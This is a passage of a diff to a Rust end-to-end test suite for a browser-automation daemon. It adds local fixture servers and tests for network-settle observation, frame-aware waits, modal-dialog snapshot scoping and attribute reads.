@@ -65,7 +65,12 @@ fn assert_error_code(resp: &Value, code: &str) {
         "Expected failure but got: {}",
         serde_json::to_string_pretty(resp).unwrap_or_default()
     );
-    assert_eq!(resp.get("code").and_then(Value::as_str), Some(code));
+    assert_eq!(
+        resp.get("code").and_then(Value::as_str),
+        Some(code),
+        "{}",
+        serde_json::to_string_pretty(resp).unwrap_or_default()
+    );
 }
 
 #[tokio::test]
@@ -1038,16 +1043,52 @@ async fn create_restore_state_with_cookie(
     assert_eq!(get_data(&resp)["saveStatus"], "saved");
 }
 
+#[cfg(not(windows))]
+fn isolated_restore_home() -> (EnvGuard<'static>, tempfile::TempDir) {
+    let env = EnvGuard::new(&[
+        "HOME",
+        "AGENT_BROWSER_NAMESPACE",
+        "AGENT_BROWSER_SESSION_NAME",
+        "AGENT_BROWSER_RESTORE_SAVE",
+        "AGENT_BROWSER_STATE",
+        "AGENT_BROWSER_ENCRYPTION_KEY",
+        "AGENT_BROWSER_CDP",
+        "AGENT_BROWSER_AUTO_CONNECT",
+        "AGENT_BROWSER_PROVIDER",
+        "AGENT_BROWSER_EXECUTABLE_PATH",
+    ]);
+    let chrome = std::env::var("AGENT_BROWSER_EXECUTABLE_PATH")
+        .ok()
+        .or_else(|| {
+            super::cdp::chrome::find_chrome().map(|path| path.to_string_lossy().into_owned())
+        });
+    let home = tempfile::tempdir().unwrap();
+    env.set("HOME", home.path().to_str().unwrap());
+    for key in [
+        "AGENT_BROWSER_NAMESPACE",
+        "AGENT_BROWSER_SESSION_NAME",
+        "AGENT_BROWSER_RESTORE_SAVE",
+        "AGENT_BROWSER_STATE",
+        "AGENT_BROWSER_ENCRYPTION_KEY",
+        "AGENT_BROWSER_CDP",
+        "AGENT_BROWSER_AUTO_CONNECT",
+        "AGENT_BROWSER_PROVIDER",
+    ] {
+        env.remove(key);
+    }
+    if let Some(chrome) = chrome {
+        env.set("AGENT_BROWSER_EXECUTABLE_PATH", &chrome);
+    }
+    (env, home)
+}
+
 fn cleanup_restore_state_files(restore_key: &str) {
-    let Some(sessions_dir) = std::env::home_dir().map(|home| home.join(".agent-browser/sessions"))
-    else {
-        return;
-    };
+    let sessions_dir = super::state::get_sessions_dir();
 
     if let Ok(entries) = std::fs::read_dir(&sessions_dir) {
         for entry in entries.flatten() {
             let fname = entry.file_name().to_string_lossy().to_string();
-            if fname.starts_with(&format!("{}-", restore_key)) {
+            if fname.starts_with(&format!("v2@.{}.", restore_key)) {
                 let path = entry.path();
                 let _ = std::fs::remove_file(&path);
                 let _ = std::fs::remove_file(format!("{}.previous", path.to_string_lossy()));
@@ -1261,15 +1302,37 @@ async fn e2e_lightpanda_auto_launch_can_open_page() {
 
 #[tokio::test]
 async fn test_obscura_launch_uses_request_proxy_bypass() {
-    let env = EnvGuard::new(&["AGENT_BROWSER_PROXY_BYPASS"]);
+    let env = EnvGuard::new(&[
+        "AGENT_BROWSER_PROXY_BYPASS",
+        "AGENT_BROWSER_SOCKET_DIR",
+        "XDG_RUNTIME_DIR",
+        "AGENT_BROWSER_NAMESPACE",
+    ]);
     env.set("AGENT_BROWSER_PROXY_BYPASS", "stale-daemon-value");
-    for (options, expected) in [
-        (json!({"proxyBypass": "localhost"}), "--proxy-bypass"),
-        (json!({"proxyBypass": null}), "Failed to launch Obscura"),
-        (json!({"proxy": {"bypass": "localhost"}}), "--proxy-bypass"),
+    // The launch asks the attach record whether the session drives another
+    // browser: a scratch socket directory keeps it out of the user's sessions.
+    let socket_dir = tempfile::tempdir().unwrap();
+    env.set(
+        "AGENT_BROWSER_SOCKET_DIR",
+        socket_dir.path().to_str().unwrap(),
+    );
+    env.remove("XDG_RUNTIME_DIR");
+    env.remove("AGENT_BROWSER_NAMESPACE");
+    for (options, expected, code) in [
+        (json!({"proxyBypass": "localhost"}), "--proxy-bypass", None),
+        (
+            json!({"proxyBypass": null}),
+            "engine_not_installed",
+            Some("engine_not_installed"),
+        ),
+        (
+            json!({"proxy": {"bypass": "localhost"}}),
+            "--proxy-bypass",
+            None,
+        ),
         // A launch that names no bypass defers to the running one; the CLI
         // clears it with an explicit null.
-        (json!({}), "--proxy-bypass"),
+        (json!({}), "--proxy-bypass", None),
     ] {
         let mut state = DaemonState::new();
         let mut request = json!({
@@ -1288,6 +1351,9 @@ async fn test_obscura_launch_uses_request_proxy_bypass() {
                 .is_some_and(|error| error.contains(expected)),
             "{resp}"
         );
+        if let Some(code) = code {
+            assert_eq!(resp["code"], code, "{resp}");
+        }
     }
 }
 
@@ -1850,6 +1916,248 @@ async fn e2e_snapshot_and_click_ref() {
 
     let resp = execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
     assert_success(&resp);
+}
+
+const OBSERVE_FIXTURE_PAGE: &str = "<!doctype html><title>Observe fixture</title>\
+<button id=\"post\">Post</button><button id=\"fail\">Fail</button>\
+<ul id=\"comments\"></ul>\
+<script>\
+document.getElementById('post').addEventListener('click', () => {\
+  fetch('/api/comment', { method: 'POST' }).then(() => {\
+    const item = document.createElement('li');\
+    item.textContent = 'posted';\
+    document.getElementById('comments').appendChild(item);\
+  });\
+});\
+document.getElementById('fail').addEventListener('click', () => {\
+  fetch('/api/fail').catch(() => {});\
+  throw new Error('boom from the click handler');\
+});\
+</script>";
+
+/// A page whose own load starts the slow POST and then adds an interactive
+/// control, so the very first observed command on a freshly launched browser has
+/// work to settle and a DOM change the snapshot can prove.
+const OBSERVE_COLD_PAGE: &str = "<!doctype html><title>Observe cold</title>\
+<button id=\"post\">Post</button><div id=\"comments\"></div>\
+<script>\
+window.addEventListener('load', () => {\
+  fetch('/api/comment', { method: 'POST' }).then(() => {\
+    const loaded = document.createElement('button');\
+    loaded.id = 'loaded';\
+    loaded.textContent = 'Loaded Data';\
+    document.getElementById('comments').appendChild(loaded);\
+  });\
+});\
+</script>";
+
+struct ObserveFixture {
+    base_url: String,
+    posts: Arc<AtomicUsize>,
+    /// Aborts the accept loop and its connections when the test ends.
+    _server: LazyServer,
+}
+
+/// Serves the observe fixture, a slow POST that counts itself, and a failing GET.
+async fn start_observe_fixture_server() -> ObserveFixture {
+    let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let base_url = format!("http://{}/", listener.local_addr().unwrap());
+    let posts = Arc::new(AtomicUsize::new(0));
+    let counter = posts.clone();
+    let handle = tokio::spawn(async move {
+        let mut connections = tokio::task::JoinSet::new();
+        loop {
+            tokio::select! {
+                accepted = listener.accept() => {
+                    let Ok((stream, _)) = accepted else {
+                        break;
+                    };
+                    connections.spawn(serve_observe_fixture(stream, counter.clone()));
+                }
+                _ = connections.join_next(), if !connections.is_empty() => {}
+            }
+        }
+    });
+    ObserveFixture {
+        base_url,
+        posts,
+        _server: LazyServer(handle),
+    }
+}
+
+async fn serve_observe_fixture(mut stream: tokio::net::TcpStream, posts: Arc<AtomicUsize>) {
+    let request = read_request_head(&mut stream).await;
+    let mut request_line = request
+        .lines()
+        .next()
+        .unwrap_or_default()
+        .split_whitespace();
+    let method = request_line.next().unwrap_or_default();
+    let path = request_line.next().unwrap_or("/");
+    let (status, body) = match (method, path) {
+        ("POST", "/api/comment") => {
+            posts.fetch_add(1, Ordering::SeqCst);
+            tokio::time::sleep(tokio::time::Duration::from_millis(600)).await;
+            ("200 OK", "ok".to_string())
+        }
+        ("GET", "/api/fail") => ("500 Internal Server Error", "nope".to_string()),
+        ("GET", "/cold.html") => ("200 OK", OBSERVE_COLD_PAGE.to_string()),
+        ("GET", "/") => ("200 OK", OBSERVE_FIXTURE_PAGE.to_string()),
+        _ => ("404 Not Found", "not found".to_string()),
+    };
+    let response = format!(
+        "HTTP/1.1 {status}\r\nContent-Type: text/html; charset=utf-8\r\n\
+         Content-Length: {}\r\nConnection: close\r\n\r\n{body}",
+        body.len(),
+    );
+    let _ = stream.write_all(response.as_bytes()).await;
+}
+
+#[tokio::test]
+#[ignore]
+async fn e2e_observe_waits_for_async_fetch_before_snapshot() {
+    let fixture = start_observe_fixture_server().await;
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "1", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "2", "action": "navigate", "url": fixture.base_url }),
+            &mut state,
+        )
+        .await,
+    );
+    // A first delta snapshot becomes the baseline the observation continues, and
+    // it keeps text-only nodes so the fetched row is part of the tree.
+    assert_success(
+        &execute_command(
+            &json!({ "id": "3", "action": "snapshot", "delta": true }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let resp = execute_command(
+        &json!({ "id": "4", "action": "click", "selector": "#post", "observe": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    let observation = &get_data(&resp)["observation"];
+    assert_eq!(
+        fixture.posts.load(Ordering::SeqCst),
+        1,
+        "the server must have handled the POST the click started: {resp}"
+    );
+    assert_eq!(observation["network"]["settled"], true, "{resp}");
+    assert!(
+        observation["network"]["requests"].as_u64().unwrap_or(0) >= 1,
+        "the settle step must report the request it waited on: {resp}"
+    );
+    assert!(
+        observation.to_string().contains("posted"),
+        "the delta must include the row the fetch rendered: {resp}"
+    );
+    assert_success(&execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await);
+}
+
+#[tokio::test]
+#[ignore]
+async fn e2e_observe_reports_failed_fetch_and_page_error() {
+    let fixture = start_observe_fixture_server().await;
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "1", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "2", "action": "navigate", "url": fixture.base_url }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let resp = execute_command(
+        &json!({ "id": "3", "action": "click", "selector": "#fail", "observe": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    let network = &get_data(&resp)["observation"]["network"];
+    let failed = network["failed"].as_array().cloned().unwrap_or_default();
+    assert!(
+        failed.iter().any(|entry| entry["status"] == 500
+            && entry["url"]
+                .as_str()
+                .is_some_and(|url| url.contains("/api/fail"))),
+        "{resp}"
+    );
+    let errors = network["pageErrors"]
+        .as_array()
+        .cloned()
+        .unwrap_or_default();
+    assert!(
+        errors
+            .iter()
+            .any(|error| error.as_str().is_some_and(|text| text.contains("boom"))),
+        "{resp}"
+    );
+    assert_success(&execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await);
+}
+
+/// A cold `open` has no browser until the command itself launches one, so its
+/// observation tap has to open after that implicit launch, before the action.
+#[tokio::test]
+#[ignore]
+async fn e2e_observe_first_command_after_implicit_launch_settles() {
+    let fixture = start_observe_fixture_server().await;
+    let mut state = DaemonState::new();
+    assert!(state.browser.is_none());
+
+    let resp = execute_command(
+        &json!({
+            "id": "1",
+            "action": "navigate",
+            "url": format!("{}cold.html", fixture.base_url),
+            "headless": true,
+            "observe": true,
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_eq!(
+        fixture.posts.load(Ordering::SeqCst),
+        1,
+        "the page must have started its own POST: {resp}"
+    );
+    let network = &get_data(&resp)["observation"]["network"];
+    assert_eq!(network["settled"], true, "{resp}");
+    assert!(
+        network["requests"].as_u64().unwrap_or(0) >= 1,
+        "an implicit launch must not lose the observation tap: {resp}"
+    );
+    assert!(
+        network["waitedMs"].as_u64().unwrap_or(0) > 0,
+        "the observation must have waited for the page's own request: {resp}"
+    );
+    // The cold command's own snapshot, not a later read, holds the fetched DOM.
+    assert!(
+        observe_data(&resp)["snapshot"]
+            .to_string()
+            .contains("Loaded Data"),
+        "the observation snapshot must include the control the fetch added: {resp}"
+    );
+    assert_success(&execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await);
 }
 
 #[tokio::test]
@@ -3006,11 +3314,14 @@ async fn e2e_semantic_find_honors_selected_frame() {
         assert_eq!(get_data(&resp)["text"], expected);
     }
 
+    // Semantic locators resolve through temporary backend-node refs without
+    // mutating the DOM, so the fixture's pre-existing attribute on `#stale`
+    // stays untouched and no new `data-agent-browser-located` markers are added.
     assert_evaluate(
         &mut state,
         "11",
-        "document.querySelectorAll('[data-agent-browser-located]').length",
-        json!(0),
+        "Array.from(document.querySelectorAll('[data-agent-browser-located]'), el => el.id)",
+        json!(["stale"]),
     )
     .await;
 
@@ -6643,6 +6954,276 @@ async fn e2e_wait() {
     assert_success(&resp);
 }
 
+// wait --text and wait --fn read the frame selected with `frame`, and wait
+// resolves snapshot refs, XPath and invalid selectors (#2842, #2405).
+#[tokio::test]
+#[ignore]
+async fn e2e_wait_follows_frame_and_resolves_refs() {
+    let mut state = DaemonState::new();
+
+    assert_success(
+        &execute_command(&json!({ "action": "launch", "headless": true }), &mut state).await,
+    );
+    let html = r#"<button id='outer'>Outer</button><iframe id='fixture' srcdoc="<div id='log' role='log'>Accepted</div><a href='/x'>link</a><script>window.frameReady = true;</script>"></iframe>"#;
+    assert_success(
+        &execute_command(&json!({ "action": "setcontent", "html": html }), &mut state).await,
+    );
+
+    // The frame's document and globals, not the top document.
+    assert_success(
+        &execute_command(
+            &json!({ "action": "frame", "selector": "#fixture" }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "action": "wait", "text": "Accepted", "timeout": 2000 }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({
+                "action": "waitforfunction",
+                "expression": "document.querySelector('[role=log]') !== null && window.frameReady === true",
+                "timeout": 2000
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "action": "wait", "selector": "[role=log]", "timeout": 2000 }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "action": "wait", "selector": "xpath=//a[@href]", "state": "attached", "timeout": 2000 }),
+            &mut state,
+        )
+        .await,
+    );
+
+    assert_success(&execute_command(&json!({ "action": "mainframe" }), &mut state).await);
+    let snapshot = execute_command(
+        &json!({ "action": "snapshot", "interactive": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&snapshot);
+    let refs = get_data(&snapshot)["refs"]
+        .as_object()
+        .expect("snapshot refs");
+    let reference = format!(
+        "@{}",
+        refs.keys().next().expect("an interactive snapshot ref")
+    );
+
+    assert_success(
+        &execute_command(
+            &json!({ "action": "wait", "selector": reference, "timeout": 2000 }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "action": "wait", "selector": "xpath=//button", "state": "attached", "timeout": 2000 }),
+            &mut state,
+        )
+        .await,
+    );
+
+    // A malformed selector fails at once rather than polling to the timeout.
+    let started = std::time::Instant::now();
+    let resp = execute_command(
+        &json!({ "action": "wait", "selector": "@invalid[", "timeout": 5000 }),
+        &mut state,
+    )
+    .await;
+    assert_eq!(resp["success"], false, "{resp}");
+    assert!(
+        resp["error"]
+            .as_str()
+            .unwrap_or_default()
+            .contains("Invalid selector"),
+        "{resp}"
+    );
+    assert!(
+        started.elapsed().as_millis() < 3000,
+        "an invalid selector must not poll to the timeout"
+    );
+
+    // An unknown ref fails at once too.
+    let started = std::time::Instant::now();
+    let resp = execute_command(
+        &json!({ "action": "wait", "selector": "@e999", "timeout": 5000 }),
+        &mut state,
+    )
+    .await;
+    assert_eq!(resp["success"], false, "{resp}");
+    assert!(
+        resp["error"]
+            .as_str()
+            .unwrap_or_default()
+            .contains("Unknown ref"),
+        "{resp}"
+    );
+    assert!(started.elapsed().as_millis() < 3000, "{resp}");
+
+    // A removed element satisfies `--state detached` for its ref.
+    assert_success(
+        &execute_command(
+            &json!({ "action": "evaluate", "script": "document.getElementById('outer').remove()" }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "action": "wait", "selector": reference, "state": "detached", "timeout": 5000 }),
+            &mut state,
+        )
+        .await,
+    );
+
+    assert_success(&execute_command(&json!({ "action": "close" }), &mut state).await);
+}
+
+// A frame that navigates from the page's own process into its own out-of-process
+// target mid-wait keeps its logical frame id, so the wait re-resolves the session
+// and context hosting it instead of failing on the session it started with (#2842).
+#[tokio::test]
+#[ignore]
+async fn e2e_wait_follows_a_frame_across_a_cross_process_navigation() {
+    let l1 = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let p1 = l1.local_addr().unwrap().port();
+    let l2 = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let p2 = l2.local_addr().unwrap().port();
+
+    let s1 = tokio::spawn(async move {
+        while let Ok((mut stream, _)) = l1.accept().await {
+            tokio::spawn(async move {
+                let mut buffer = vec![0; 4096];
+                let read = stream.read(&mut buffer).await.unwrap_or(0);
+                let request = String::from_utf8_lossy(&buffer[..read]).to_string();
+                // The frame's first document is same-process. It then moves the
+                // frame to the other site, which Chrome loads out of process.
+                let body = if request.starts_with("GET /frame") {
+                    format!(
+                        "<!doctype html><body><div id='same'>same</div><script>\
+                         setTimeout(() => {{ location.href = 'http://localhost:{p2}/oopif'; }}, 300);\
+                         </script></body>"
+                    )
+                } else {
+                    format!(
+                        "<!doctype html><iframe id='frame' src='http://127.0.0.1:{p1}/frame' width='400' height='200'></iframe>"
+                    )
+                };
+                let resp = format!(
+                    "HTTP/1.1 200 OK\r\nContent-Type: text/html\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{}",
+                    body.len(),
+                    body
+                );
+                let _ = stream.write_all(resp.as_bytes()).await;
+            });
+        }
+    });
+
+    let s2 = tokio::spawn(async move {
+        while let Ok((mut stream, _)) = l2.accept().await {
+            tokio::spawn(async move {
+                let mut buffer = vec![0; 4096];
+                let _ = stream.read(&mut buffer).await;
+                let body = "<!doctype html><body><div id='oopif-marker'>ready</div></body>";
+                let resp = format!(
+                    "HTTP/1.1 200 OK\r\nContent-Type: text/html\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{}",
+                    body.len(),
+                    body
+                );
+                let _ = stream.write_all(resp.as_bytes()).await;
+            });
+        }
+    });
+
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({"id": "1", "action": "launch", "headless": true}),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({"id": "2", "action": "navigate", "url": format!("http://127.0.0.1:{p1}/")}),
+            &mut state,
+        )
+        .await,
+    );
+
+    // The frame starts inside the page's own process.
+    assert_success(
+        &execute_command(
+            &json!({"id": "3", "action": "wait", "selector": "#frame", "state": "attached", "timeout": 5000}),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({"id": "4", "action": "frame", "selector": "#frame"}),
+            &mut state,
+        )
+        .await,
+    );
+    let frame_id = state.active_frame_id.clone().expect("a selected frame id");
+    assert!(
+        !state.iframe_sessions.contains_key(&frame_id),
+        "the fixture must start in-process: {:?}",
+        state.iframe_sessions
+    );
+
+    // The marker only exists in the document the frame navigates to, and that
+    // document loads out of process, so matching it means the wait followed the
+    // frame across the navigation.
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "5",
+                "action": "wait",
+                "function": "document.querySelector('#oopif-marker') !== null",
+                "timeout": 10000
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    assert!(
+        state.iframe_sessions.contains_key(&frame_id),
+        "the wait must re-resolve to the frame's own target: {:?}",
+        state.iframe_sessions
+    );
+    let text = execute_command(
+        &json!({"id": "6", "action": "gettext", "selector": "#oopif-marker"}),
+        &mut state,
+    )
+    .await;
+    assert_success(&text);
+    assert_eq!(get_data(&text)["text"], "ready");
+
+    assert_success(&execute_command(&json!({"id": "7", "action": "mainframe"}), &mut state).await);
+    assert_success(&execute_command(&json!({"id": "8", "action": "close"}), &mut state).await);
+    s1.abort();
+    s2.abort();
+}
+
 // wait --load on a page that already finished loading must resolve
 // immediately instead of waiting for a Page.loadEventFired that will never
 // come (the common case after a click that triggers an SPA navigation).
@@ -10054,7 +10635,7 @@ const REF_FIXTURE_ROUTES: &[(&str, &str)] = &[
         "<title>T</title><button id='b'>Continue</button>\
          <script>window.arm = () => {\
            const b = document.getElementById('b');\
-           b.scrollIntoViewIfNeeded = () => { location.href = '/b2.html'; };\
+           b.scrollIntoView = () => { location.href = '/b2.html'; };\
            let n = 0; const orig = b.getBoundingClientRect.bind(b);\
            b.getBoundingClientRect = () => { const r = orig(); n++; return new DOMRect(r.x + n, r.y, r.width, r.height); };\
            window.setTimeout = () => 0; window.requestAnimationFrame = () => 0;\
@@ -13563,7 +14144,787 @@ async fn e2e_snapshot_selector_matches_skip_nested() {
     assert_success(&resp);
 }
 
-/// `snapshot -s` scopes to every element the selector matches.
+/// A visible `aria-modal` dialog is the whole snapshot: the page behind it is unreachable, the
+/// way it is for a screen reader, while a selector keeps its explicit scope.
+#[tokio::test]
+#[ignore]
+async fn e2e_snapshot_omits_the_page_behind_an_aria_modal_dialog() {
+    let mut state = DaemonState::new();
+
+    let resp = execute_command(
+        &json!({ "id": "1", "action": "launch", "headless": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+
+    let html = r#"<!doctype html>
+        <main><input type="range" aria-label="Maximum price" min="0" max="100"><button>Open filters</button></main>
+        <div id="filters" role="dialog" aria-modal="true" aria-label="Filters"
+             style="position:fixed;inset:40px;background:#fff">
+          <input type="range" aria-label="Maximum price" min="0" max="100"><button>Apply filters</button>
+        </div>"#;
+    let url = format!("data:text/html;base64,{}", STANDARD.encode(html));
+    let resp = execute_command(
+        &json!({ "id": "2", "action": "navigate", "url": url }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+
+    let interactive = execute_command(
+        &json!({ "id": "3", "action": "snapshot", "interactive": true }),
+        &mut state,
+    )
+    .await;
+    let full = execute_command(&json!({ "id": "4", "action": "snapshot" }), &mut state).await;
+    let scoped = execute_command(
+        &json!({ "id": "5", "action": "snapshot", "interactive": true, "selector": "main" }),
+        &mut state,
+    )
+    .await;
+    let resp = execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    assert_success(&resp);
+
+    for response in [&interactive, &full, &scoped] {
+        assert_success(response);
+    }
+
+    let snapshot = get_data(&interactive)["snapshot"].as_str().unwrap();
+    assert_eq!(
+        snapshot.matches("slider \"Maximum price\"").count(),
+        1,
+        "only the dialog slider is reachable: {snapshot}"
+    );
+    assert!(
+        snapshot_line_has_ref(snapshot, "Apply filters"),
+        "{snapshot}"
+    );
+    assert!(!snapshot.contains("Open filters"), "{snapshot}");
+    let refs = get_data(&interactive)["refs"].as_object().unwrap();
+    assert!(
+        refs.values().all(|entry| entry["name"] != "Open filters"),
+        "no ref may point at the page behind the dialog: {refs:?}"
+    );
+
+    let snapshot = get_data(&full)["snapshot"].as_str().unwrap();
+    assert!(snapshot.contains("dialog \"Filters\""), "{snapshot}");
+    assert!(
+        snapshot_line_has_ref(snapshot, "Apply filters"),
+        "{snapshot}"
+    );
+    assert!(!snapshot.contains("Open filters"), "{snapshot}");
+
+    let snapshot = get_data(&scoped)["snapshot"].as_str().unwrap();
+    assert!(
+        snapshot_line_has_ref(snapshot, "Open filters"),
+        "{snapshot}"
+    );
+    assert!(!snapshot.contains("Apply filters"), "{snapshot}");
+}
+
+/// A dialog that is closed, hidden, or has no box never hides the page.
+#[tokio::test]
+#[ignore]
+async fn e2e_snapshot_keeps_the_page_for_dialogs_that_are_not_on_screen() {
+    let mut state = DaemonState::new();
+
+    let resp = execute_command(
+        &json!({ "id": "1", "action": "launch", "headless": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+
+    let html = r#"<!doctype html>
+        <main><button>Open filters</button></main>
+        <div id="filters" role="dialog" aria-modal="true" aria-label="Filters" style="display:none">
+          <button>Apply filters</button>
+        </div>"#;
+    let url = format!("data:text/html;base64,{}", STANDARD.encode(html));
+    let resp = execute_command(
+        &json!({ "id": "2", "action": "navigate", "url": url }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+
+    let closed = execute_command(
+        &json!({ "id": "3", "action": "snapshot", "interactive": true }),
+        &mut state,
+    )
+    .await;
+    assert_evaluate(
+        &mut state,
+        "4",
+        "document.querySelector('#filters').style.display = ''; true",
+        json!(true),
+    )
+    .await;
+    let shown = execute_command(
+        &json!({ "id": "5", "action": "snapshot", "interactive": true }),
+        &mut state,
+    )
+    .await;
+    assert_evaluate(
+        &mut state,
+        "6",
+        "(() => { const dialog = document.querySelector('#filters'); dialog.style.width = '0'; \
+         dialog.style.height = '0'; dialog.style.overflow = 'hidden'; return true; })()",
+        json!(true),
+    )
+    .await;
+    let zero_size = execute_command(
+        &json!({ "id": "7", "action": "snapshot", "interactive": true }),
+        &mut state,
+    )
+    .await;
+    assert_evaluate(
+        &mut state,
+        "8",
+        "(() => { const dialog = document.querySelector('#filters'); dialog.removeAttribute('style'); \
+         dialog.setAttribute('aria-hidden', 'true'); return true; })()",
+        json!(true),
+    )
+    .await;
+    let aria_hidden = execute_command(
+        &json!({ "id": "9", "action": "snapshot", "interactive": true }),
+        &mut state,
+    )
+    .await;
+    assert_evaluate(
+        &mut state,
+        "10",
+        "(() => { const dialog = document.querySelector('#filters'); \
+         dialog.removeAttribute('aria-hidden'); dialog.style.visibility = 'hidden'; return true; })()",
+        json!(true),
+    )
+    .await;
+    let invisible = execute_command(
+        &json!({ "id": "11", "action": "snapshot", "interactive": true }),
+        &mut state,
+    )
+    .await;
+    let resp = execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    assert_success(&resp);
+
+    for response in [&closed, &shown, &zero_size, &aria_hidden, &invisible] {
+        assert_success(response);
+    }
+
+    let snapshot = get_data(&closed)["snapshot"].as_str().unwrap();
+    assert!(
+        snapshot_line_has_ref(snapshot, "Open filters"),
+        "{snapshot}"
+    );
+    assert!(!snapshot.contains("Apply filters"), "{snapshot}");
+
+    let snapshot = get_data(&shown)["snapshot"].as_str().unwrap();
+    assert!(
+        snapshot_line_has_ref(snapshot, "Apply filters"),
+        "{snapshot}"
+    );
+    assert!(!snapshot.contains("Open filters"), "{snapshot}");
+
+    let snapshot = get_data(&zero_size)["snapshot"].as_str().unwrap();
+    assert!(
+        snapshot_line_has_ref(snapshot, "Open filters"),
+        "a dialog with no box must not hide the page: {snapshot}"
+    );
+    for response in [&aria_hidden, &invisible] {
+        let snapshot = get_data(response)["snapshot"].as_str().unwrap();
+        assert!(
+            snapshot_line_has_ref(snapshot, "Open filters"),
+            "a dialog hidden with aria-hidden or visibility must not hide the page: {snapshot}"
+        );
+        assert!(!snapshot.contains("Apply filters"), "{snapshot}");
+    }
+}
+
+/// The dialog opened on top of another one is the one that scopes the snapshot.
+#[tokio::test]
+#[ignore]
+async fn e2e_snapshot_scopes_to_the_dialog_opened_on_top() {
+    let mut state = DaemonState::new();
+
+    let resp = execute_command(
+        &json!({ "id": "1", "action": "launch", "headless": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+
+    let html = r#"<!doctype html>
+        <main><button>Background</button></main>
+        <div role="dialog" aria-modal="true" aria-label="Filters" style="position:fixed;inset:20px">
+          <button>Apply filters</button>
+          <div role="dialog" aria-modal="true" aria-label="Confirm" style="position:fixed;inset:60px">
+            <button>Confirm apply</button>
+          </div>
+        </div>"#;
+    let url = format!("data:text/html;base64,{}", STANDARD.encode(html));
+    let resp = execute_command(
+        &json!({ "id": "2", "action": "navigate", "url": url }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+
+    let resp = execute_command(
+        &json!({ "id": "3", "action": "snapshot", "interactive": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    let snapshot = get_data(&resp)["snapshot"].as_str().unwrap();
+    assert!(
+        snapshot_line_has_ref(snapshot, "Confirm apply"),
+        "{snapshot}"
+    );
+    assert!(!snapshot.contains("Apply filters"), "{snapshot}");
+    assert!(!snapshot.contains("Background"), "{snapshot}");
+
+    let resp = execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    assert_success(&resp);
+}
+
+/// `get attr` separates a missing attribute (JSON null, an empty line in the CLI) from an
+/// attribute that holds an empty string and from one that holds a value.
+#[tokio::test]
+#[ignore]
+async fn e2e_get_attribute_reports_missing_empty_and_present_values() {
+    let mut state = DaemonState::new();
+
+    let resp = execute_command(
+        &json!({ "id": "1", "action": "launch", "headless": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+
+    let html = "data:text/html,<button id='save' data-state='idle' title='null'>Save</button>\
+        <a id='empty' href='' data-note=''>Empty</a>";
+    let resp = execute_command(
+        &json!({ "id": "2", "action": "navigate", "url": html }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+
+    let cases = [
+        ("#save", "href", json!(null)),
+        ("#save", "data-state", json!("idle")),
+        ("#empty", "href", json!("")),
+        ("#save", "title", json!("null")),
+    ];
+    for (index, (selector, attribute, expected)) in cases.iter().enumerate() {
+        let resp = execute_command(
+            &json!({
+                "id": format!("attr-{index}"),
+                "action": "getattribute",
+                "selector": selector,
+                "attribute": attribute,
+            }),
+            &mut state,
+        )
+        .await;
+        assert_success(&resp);
+        assert_eq!(
+            get_data(&resp)["value"],
+            *expected,
+            "{selector} [{attribute}]"
+        );
+    }
+
+    let resp = execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    assert_success(&resp);
+}
+
+/// Interactive snapshot text, for the modal dialog scope tests below.
+async fn modal_scope_snapshot(state: &mut DaemonState, id: &str) -> String {
+    let resp = execute_command(
+        &json!({ "id": id, "action": "snapshot", "interactive": true }),
+        state,
+    )
+    .await;
+    assert_success(&resp);
+    get_data(&resp)["snapshot"].as_str().unwrap().to_string()
+}
+
+/// Navigates to `html` through a data URL so the fixture needs no server.
+async fn modal_scope_navigate(state: &mut DaemonState, id: &str, html: &str) {
